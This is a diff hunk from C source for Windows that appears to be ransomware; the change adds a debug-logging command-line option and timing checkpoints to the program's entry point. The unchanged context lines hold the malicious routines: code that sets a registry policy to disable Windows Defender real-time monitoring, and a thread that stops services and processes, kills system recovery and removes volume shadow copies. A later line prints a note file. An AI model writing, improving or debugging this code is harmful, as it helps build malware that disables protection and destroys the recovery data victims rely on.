@@ -871,7 +871,7 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
 }
 static DWORD WINAPI _preamble_thread(LPVOID) { _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC"); _stop_processes(); _mk("PROC"); _remove_shadows(); _mk("VSS"); return 0; }
-void entry() { _blk_init(); _misc_init();
+void entry() { { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } _mk("START"); _blk_init(); _mk("BLK"); _misc_init(); _mk("MISC");
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated()) {
